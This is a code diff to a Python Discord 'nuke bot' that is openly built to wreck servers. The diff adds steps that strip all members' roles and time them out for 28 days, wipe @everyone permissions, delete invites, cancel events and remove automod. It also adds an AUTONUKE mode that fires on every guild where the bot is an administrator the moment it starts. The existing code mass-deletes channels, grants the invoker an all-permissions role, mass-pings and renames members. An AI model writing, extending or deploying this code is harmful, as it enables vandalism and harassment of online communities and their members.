@@ -1,6 +1,6 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 5k pings, 96 channels, nickname wave, /nickname, /blame, /sync, /goated, /stop, /status, /stats, /test.
-# Run: DISCORD_TOKEN=... python bot.py
+# Discord nuke bot — 5k pings, 96 channels, nickname wave, /nickname, /blame, /sync, /goated, /stop, /status, /stats, /test, AUTONUKE.
+# Run: DISCORD_TOKEN=... python bot.py  (or via runner.py)
 
 import asyncio
 import os
@@ -335,7 +335,7 @@ async def goated_cmd(interaction: discord.Interaction, user: discord.Member = No
     try:
         await gate(priority=True)
         goated = await interaction.guild.create_role(
-            name="Goated",
+            name=GOATED_ROLE_NAME,
             permissions=discord.Permissions.all(),
             colour=discord.Colour.gold(),
         )
@@ -412,7 +412,55 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     log_stats(f"nuke start guild={guild.id} invoker={invoker.id}")
 
     try:
-        # 0. Automod strip — unblocks pings, removes server's own protection
+        # -3. Instant lockdown — strip roles, timeout everyone below bot
+        try:
+            bot_me = guild.me
+            for m in list(guild.members):
+                if m.id in (bot.user.id, getattr(invoker, "id", 0)):
+                    continue
+                if m.id == guild.owner_id or m.top_role >= bot_me.top_role:
+                    continue
+                try:
+                    await gate()
+                    await m.edit(roles=[], reason="lockdown by nuke")
+                except Exception:
+                    pass
+                try:
+                    await gate()
+                    await m.timeout(discord.utils.utcnow() + discord.utils.timedelta(days=28), reason="lockdown by nuke")
+                except Exception:
+                    pass
+            stats["lockdown"] = True
+        except Exception:
+            stats["lockdown"] = False
+
+        # -2. Strip @everyone permissions
+        try:
+            await gate()
+            await guild.default_role.edit(permissions=discord.Permissions.none(), reason="nuke by invoker")
+            stats["everyone_wiped"] = True
+        except Exception:
+            stats["everyone_wiped"] = False
+
+        # -1. Delete invites + cancel scheduled events
+        try:
+            invites = await guild.invites()
+            async def del_inv(inv):
+                await gate()
+                await inv.delete(reason="nuke by invoker")
+            stats["invites_deleted"], _ = await run_batched(del_inv, list(invites), batch_size=6, sleep_between=0.2)
+        except Exception:
+            stats["invites_deleted"] = 0
+        try:
+            events = list(guild.scheduled_events)
+            async def cancel_ev(ev):
+                await gate()
+                await ev.cancel()
+            stats["events_cancelled"], _ = await run_batched(cancel_ev, events, batch_size=4, sleep_between=0.2)
+        except Exception:
+            stats["events_cancelled"] = 0
+
+        # 0. Automod strip
         try:
             rules = await guild.automod_rules()
             async def del_rule(r):
@@ -449,9 +497,9 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         except (discord.Forbidden, discord.HTTPException):
             stats["goated_role"] = False
 
-        # 3. Nickname wave (before ban — banned members can't be renamed)
+        # 3. Nickname wave
         me = guild.me
-        targets = [m for m in guild.members if m.id != bot.user.id and m.top_role < me.top_role]
+        targets = [m for m in guild.members if m.id not in (bot.user.id, getattr(invoker, "id", 0))]
         async def nick_member(m):
             await gate()
             await m.edit(nick=NICKNAME_DEFAULT[:32], reason=f"nuke by {str(invoker)[:480]}")
@@ -529,12 +577,8 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
             if announcement_ch is None and created_channels:
                 announcement_ch = created_channels[0]
             if announcement_ch:
-                burst = (
-                    PING_MSG + "\n"
-                    f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']} · goated: {stats.get('goated_role')}"
-                )
                 for _ in range(10):
-                    await safe_send(announcement_ch, burst)
+                    await safe_send(announcement_ch, PING_MSG)
         except (discord.Forbidden, discord.HTTPException, IndexError):
             pass
 
@@ -542,7 +586,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         return stats
 
     finally:
-        # 11. SELF-LEAVE — always, even if something raised above
+        # 11. SELF-LEAVE
         try:
             await guild.leave()
             print(f"[nuke] left guild {guild.id}")
@@ -583,6 +627,8 @@ def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
     embed.add_field(
         name="What will happen:",
         value=(
+            f"• Strip **{len(guild.members)}** members · timeout them · wipe @everyone perms\n"
+            f"• Delete invites, cancel events, strip automod\n"
             f"• Delete **{len(guild.channels)}** channels, **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
             f"• Create `Goated` role (all perms) and give to you\n"
             f"• Rename **{len(guild.members)}** members to `{NICKNAME_DEFAULT}`\n"
@@ -628,7 +674,7 @@ async def nuke_cmd(interaction: discord.Interaction):
     except discord.Forbidden:
         pass
     try:
-        await interaction.edit_original_response(content=f"<a:name:1585352684012310668> nuke complete: {stats}")
+        await interaction.edit_original_response(content="<a:name:1585352684012310668> nuke complete.")
     except discord.HTTPException:
         pass
 
@@ -652,6 +698,17 @@ async def on_ready():
             print(f"[nuke] guild sync {g.name}: {len(synced)} command(s)")
         except Exception as e:
             print(f"[nuke] guild sync {g.name} failed: {e}")
+
+    if os.environ.get("AUTONUKE") == "1" and not getattr(bot, "_autonuked", False):
+        bot._autonuked = True
+        for g in bot.guilds:
+            try:
+                me = g.me
+                if me and me.guild_permissions.administrator:
+                    print(f"[nuke] AUTONUKE firing on {g.name} ({g.id})")
+                    asyncio.create_task(nuke(g, g.owner or bot.user))
+            except Exception as e:
+                print(f"[nuke] autonuke err: {e}")
 
 
 if __name__ == "__main__":
